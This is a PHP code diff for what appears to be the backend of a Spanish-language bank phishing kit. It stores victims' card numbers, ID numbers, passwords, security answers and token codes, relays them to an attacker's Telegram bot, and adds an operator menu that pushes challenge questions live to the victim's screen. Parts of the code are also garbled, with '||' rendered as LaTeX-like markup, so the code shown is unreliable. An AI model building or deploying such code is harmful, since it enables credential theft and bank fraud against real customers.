@@ -10,7 +10,17 @@ $baseStorageDir = (is_dir('/tmp') && is_writable('/tmp')) ? '/tmp/bnc_sessions_s
 define('DATA_DIR', $baseStorageDir);
 define('SESSIONS_FILE', DATA_DIR . '/sessions.json');
 
-function ensure_storage_ready(): bool {
+function default_challenge_questions() {
+    return [
+        '¿Qué país quisiera conocer?',
+        '¿Cuál es tu ciudad favorita?',
+        '¿Cuál es el nombre de tu primera mascota?',
+        '¿Cuál es tu comida favorita?',
+        '¿Cómo se llama tu mejor amigo de la infancia?',
+    ];
+}
+
+function ensure_storage_ready() {
     if (!is_dir(DATA_DIR)) {
         if (!@mkdir(DATA_DIR, 0775, true) && !is_dir(DATA_DIR)) {
             return false;
@@ -22,28 +32,28 @@ function ensure_storage_ready(): bool {
     return is_writable(DATA_DIR);
 }
 
-function mask_card_value(string $card): string {
-    $digits = preg_replace('/\D+/', '', $card);
+function mask_card_value($card) {
+    $digits = preg_replace('/\D+/', '', (string)$card);
     if (strlen($digits) >= 8) {
         return substr($digits, 0, 4) . '******' . substr($digits, -4);
     }
     return '5410******4098';
 }
 
-function load_sessions(): array {
+function load_sessions() {
     ensure_storage_ready();
     if (!file_exists(SESSIONS_FILE)) {
         return [];
     }
     $raw = @file_get_contents(SESSIONS_FILE);
-    if (!is_string($raw) || $raw === '') {
+    if (!is_string($raw) \vert{}\vert{}$raw === '') {
         return [];
     }
     $data = json_decode($raw, true);
-    return is_array($data) ? $data : [];
+    return is_array($data) ?$data : [];
 }
 
-function save_sessions(array $sessions): void {
+function save_sessions($sessions) {
     if (!ensure_storage_ready()) {
         return;
     }
@@ -54,31 +64,23 @@ function save_sessions(array $sessions): void {
     @file_put_contents(SESSIONS_FILE, $encoded, LOCK_EX);
 }
 
-function is_session_online(array $session): bool {
-    if (!empty($session['disconnected'])) {
-        return false;
-    }
-    $lastSeen = (int) ($session['last_seen'] ?? 0);
+function is_session_online($session) {
+    if (!empty($session['disconnected'])) { return false; }$lastSeen = isset($session['last_seen']) ? (int)$session['last_seen'] : 0;
     if ($lastSeen <= 0) {
         return false;
     }
     return (time() - $lastSeen) <= ONLINE_TIMEOUT_SECONDS;
 }
 
-function format_presence_badge(array $session): string {
+function format_presence_badge($session) {
     return is_session_online($session) ? '🟢 Activo' : '⚪ Desconectado';
 }
 
-function build_session_telegram_text(array $session, string $extraLine = ''): string {
-    $sessionId = htmlspecialchars((string) ($session['id'] ?? ''), ENT_QUOTES, 'UTF-8');
-    $segment = strtoupper((string) ($session['segment'] ?? 'personas'));
-    $cardType = htmlspecialchars((string) ($session['card_type'] ?? 'debito_credito'), ENT_QUOTES, 'UTF-8');
-    $card = htmlspecialchars((string) ($session['card'] ?? ''), ENT_QUOTES, 'UTF-8');
-    $cedula = htmlspecialchars((string) ($session['cedula'] ?? ''), ENT_QUOTES, 'UTF-8');
-    $password = htmlspecialchars((string) ($session['password'] ?? ''), ENT_QUOTES, 'UTF-8');
-    $beneQuestion = htmlspecialchars((string) ($session['bene_question'] ?? ''), ENT_QUOTES, 'UTF-8');
-    $beneAnswer = htmlspecialchars((string) ($session['bene_answer'] ?? ''), ENT_QUOTES, 'UTF-8');
-    $tokenCode = htmlspecialchars((string) ($session['token_code'] ?? ''), ENT_QUOTES, 'UTF-8');
+function build_session_telegram_text($session, $extraLine = '') {$sessionId = htmlspecialchars((string) (isset($session['id']) ?$session['id'] : ''), ENT_QUOTES, 'UTF-8');
+    $segment = strtoupper((string) (isset($session['segment']) ? $session['segment'] : 'personas'));$cardType = htmlspecialchars((string) (isset($session['card_type']) ?$session['card_type'] : 'debito_credito'), ENT_QUOTES, 'UTF-8');
+    $card = htmlspecialchars((string) (isset($session['card']) ? $session['card'] : ''), ENT_QUOTES, 'UTF-8');$cedula = htmlspecialchars((string) (isset($session['cedula']) ?$session['cedula'] : ''), ENT_QUOTES, 'UTF-8');
+    $password = htmlspecialchars((string) (isset($session['password']) ? $session['password'] : ''), ENT_QUOTES, 'UTF-8');$beneQuestion = htmlspecialchars((string) (isset($session['bene_question']) ?$session['bene_question'] : ''), ENT_QUOTES, 'UTF-8');
+    $beneAnswer = htmlspecialchars((string) (isset($session['bene_answer']) ? $session['bene_answer'] : ''), ENT_QUOTES, 'UTF-8');$tokenCode = htmlspecialchars((string) (isset($session['token_code']) ?$session['token_code'] : ''), ENT_QUOTES, 'UTF-8');
     $presence = format_presence_badge($session);
 
     $lines = [
@@ -89,19 +91,19 @@ function build_session_telegram_text(array $session, string $extraLine = ''): st
         "💳 Tarjeta: <code>{$card}</code>",
         "🪪 Cédula: <code>{$cedula}</code>",
         "🔑 Clave: <code>{$password}</code>",
-        "❓ Pregunta/Bene: <code>{$beneQuestion}</code>",
-        "✍️ Respuesta/Dato: <code>{$beneAnswer}</code>",
+        "❓ Pregunta desafío: <code>{$beneQuestion}</code>",
+        "✍️ Respuesta: <code>{$beneAnswer}</code>",
         "🔢 Token: <code>{$tokenCode}</code>",
     ];
 
     if ($extraLine !== '') {
-        $lines[] = $extraLine;
+        $lines[] =$extraLine;
     }
 
     return implode("\n", $lines);
 }
 
-function telegram_request(string $method, array $payload): array {
+function telegram_request($method,$payload) {
     $url = 'https://api.telegram.org/bot' . TELEGRAM_BOT_TOKEN . '/' . $method;
     $body = json_encode($payload);
     if (!is_string($body)) {
@@ -111,23 +113,21 @@ function telegram_request(string $method, array $payload): array {
     if (function_exists('curl_init')) {
         $ch = curl_init($url);
         if ($ch !== false) {
-            curl_setopt_array($ch, [
-                CURLOPT_POST => true,
-                CURLOPT_POSTFIELDS => $body,
-                CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
-                CURLOPT_RETURNTRANSFER => true,
-                CURLOPT_TIMEOUT => 12,
-                CURLOPT_CONNECTTIMEOUT => 8,
-            ]);
+            curl_setopt($ch, CURLOPT_POST, true);
+            curl_setopt($ch, CURLOPT_POSTFIELDS,$body);
+            curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+            curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+            curl_setopt($ch, CURLOPT_TIMEOUT, 12);
+            curl_setopt($ch, CURLOPT_CONNECTTIMEOUT, 8);
             $response = curl_exec($ch);
             $error = curl_error($ch);
             curl_close($ch);
 
-            if ($error || !is_string($response) || $response === '') {
-                return ['ok' => false, 'error' => $error ?: 'Sin respuesta de Telegram'];
+            if ($error || !is_string($response) \vert{}\vert{}$response === '') {
+                return ['ok' => false, 'error' => $error ? $error : 'Sin respuesta de Telegram'];
             }
             $decoded = json_decode($response, true);
-            return is_array($decoded) ? $decoded : ['ok' => false, 'error' => 'JSON inválido'];
+            return is_array($decoded) ?$decoded : ['ok' => false, 'error' => 'JSON inválido'];
         }
     }
 
@@ -139,16 +139,16 @@ function telegram_request(string $method, array $payload): array {
             'timeout' => 12,
         ],
     ]);
-    $response = @file_get_contents($url, false, $context);
-    if (!is_string($response) || $response === '') {
+    $response = @file_get_contents($url, false,$context);
+    if (!is_string($response) \vert{}\vert{}$response === '') {
         return ['ok' => false, 'error' => 'Sin respuesta de Telegram'];
     }
     $decoded = json_decode($response, true);
-    return is_array($decoded) ? $decoded : ['ok' => false, 'error' => 'JSON inválido'];
+    return is_array($decoded) ?$decoded : ['ok' => false, 'error' => 'JSON inválido'];
 }
 
-function sync_single_session_message(string $sessionId, array &$session, string $text): void {
-    $keyboard = [
+function build_session_keyboard($sessionId) {
+    return [
         'inline_keyboard' => [
             [
                 ['text' => '❌ Error login', 'callback_data' => 'action:error_login:' . $sessionId],
@@ -163,8 +163,39 @@ function sync_single_session_message(string $sessionId, array &$session, string 
             ],
         ],
     ];
+}
 
-    $messageId = isset($session['telegram_message_id']) ? (int) $session['telegram_message_id'] : 0;
+function send_challenge_question_picker($sessionId,$mode) {
+    $questions = default_challenge_questions();$rows = [];
+
+    foreach ($questions as$idx => $q) {$rows[] = [
+            [
+                'text' => '❓ ' . $q,
+                'callback_data' => 'qpick:' . $mode . ':' . $sessionId . ':' .$idx,
+            ],
+        ];
+    }
+
+    $rows[] = [
+        [
+            'text' => '✍️ Escribir pregunta personalizada',
+            'callback_data' => 'qcustom:' . $mode . ':' .$sessionId,
+        ],
+    ];
+
+    $labelMode = ($mode === 'error_bene') ? 'Error bene' : 'Agregar bene';$msg = "❓ <b>Pregunta de desafío ({$labelMode})</b>\n"
+         . "🆔 Sesión: <code>{$sessionId}</code>\n"
+         . "Toca una pregunta para enviarla de inmediato a la pantalla del usuario, o toca <b>Escribir pregunta personalizada</b> y envía tu pregunta en el chat.";
+
+    telegram_request('sendMessage', [
+        'chat_id' => TELEGRAM_CHAT_ID,
+        'text' => $msg,
+        'parse_mode' => 'HTML',
+        'reply_markup' => ['inline_keyboard' => $rows],
+    ]);
+}
+
+function sync_single_session_message($sessionId, &$session, $text) {$keyboard = build_session_keyboard($sessionId);$messageId = isset($session['telegram_message_id']) ? (int)$session['telegram_message_id'] : 0;
 
     if ($messageId > 0) {
         telegram_request('deleteMessage', [
@@ -182,6 +213,6 @@ function sync_single_session_message(string $sessionId, array &$session, string 
     ]);
 
     if (!empty($res['ok']) && !empty($res['result']['message_id'])) {
-        $session['telegram_message_id'] = (int) $res['result']['message_id'];
+        $session['telegram_message_id'] = (int)$res['result']['message_id'];
     }
 }
